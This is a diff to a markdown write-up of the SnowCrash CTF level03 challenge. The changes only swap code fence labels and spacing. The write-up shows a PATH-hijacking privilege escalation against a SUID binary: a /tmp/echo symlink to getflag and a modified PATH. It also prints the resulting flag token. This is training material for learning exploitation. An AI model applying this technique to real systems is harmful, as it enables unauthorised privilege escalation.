@@ -1,5 +1,5 @@
 # Abstract
-```shell
+```console
 level03@SnowCrash:~$ ln -s /bin/getflag /tmp/echo
 level03@SnowCrash:~$ export PATH="/tmp:$PATH"
 level03@SnowCrash:~$ ./level03
@@ -12,13 +12,13 @@ Check flag.Here is your token : qi0maab88jeaj46qoumi7maus
 
 ## Initial indications
 
-```shell
+```console
 level03@SnowCrash:~$ ls -l
 total 12
 -rwsr-sr-x 1 flag03 level03 8627 Mar  5  2016 level03
 ```
 
-```shell
+```console
 level03@SnowCrash:~$ find / -name flag03 -print 2>/dev/null
 level03@SnowCrash:~$
 ```
@@ -32,14 +32,15 @@ As the owner is _flag03_ we will try to use this binary to somehow get access to
 ## Binary analysis
 
 First we want to see, what happens when we execute the file. The output is as follows:
-```shell
+
+```console
 level03@SnowCrash:~$ ./level03
 Exploit me
 ```
 
 To further analyze the executable file we are going to copy it now to our host machine with [scp](https://github.com/hennneh/snow-crash/wiki/General-Information#scp).
 
-```shell
+```console
 ~$ scp -P 4242 level03@192.168.178.44:level03 .
 ```
 
@@ -59,27 +60,29 @@ The `env` command is not of utmost importance here (at maximum as a hint to look
 For this we would need to redirect our `echo` command to the command `getflag`. `getflag` will then be executed as _flag03_, due to the SUID bit permission on executable _level03_ with the given file owner _flag03_.
 A simple [symbolic link](https://github.com/hennneh/snow-crash/wiki/Commands-Tools#ln) on a file called echo to the absolute path of `getflag`.
 
-```shell
+```console
 level03@SnowCrash:~$ ln -s /bin/getflag /tmp/echo
 ```
 
 When not providing the absolute path when using a command, the environmental variable `$PATH` goes through every defined path for executables that it stores. It goes from left to right an stops once the executable (that has the same name as the command) is found. Then the command will be executed from this specific path folder.
 In our case the `$PATH` variable looks as follows:
 
-```shell
+```console
 level03@SnowCrash:~$ echo $PATH
 /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games
 ```
+
 So if we want out version of `echo` to be called, we need to inject the folder `/tmp` into the first place of our `$PATH` variable.
     
-```shell
+```console
 level03@SnowCrash:~$ export PATH="/tmp:$PATH"
 level03@SnowCrash:~$ echo $PATH
 /tmp:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games
 ```
+
 Now we just have to run the binary `level03`.
 
-```shell
+```console
 level03@SnowCrash:~$ ./level03
 Check flag.Here is your token : qi0maab88jeaj46qoumi7maus
 ```
@@ -119,7 +122,7 @@ fixing error with ln command -> https://unix.stackexchange.com/questions/79132/i
 
 ## Using [ltrace](https://man7.org/linux/man-pages/man1/ltrace.1.html#:~:text=ltrace%20is%20a%20program%20that,calls%20executed%20by%20the%20program.) to analyze the binary (as alternative to ida)
 
-```shell
+```console
 level03@SnowCrash:~$ ltrace ./level03 
 __libc_start_main(0x80484a4, 1, 0xbffff7e4, 0x8048510, 0x8048580 <unfinished ...>
 getegid()                                                   = 2003
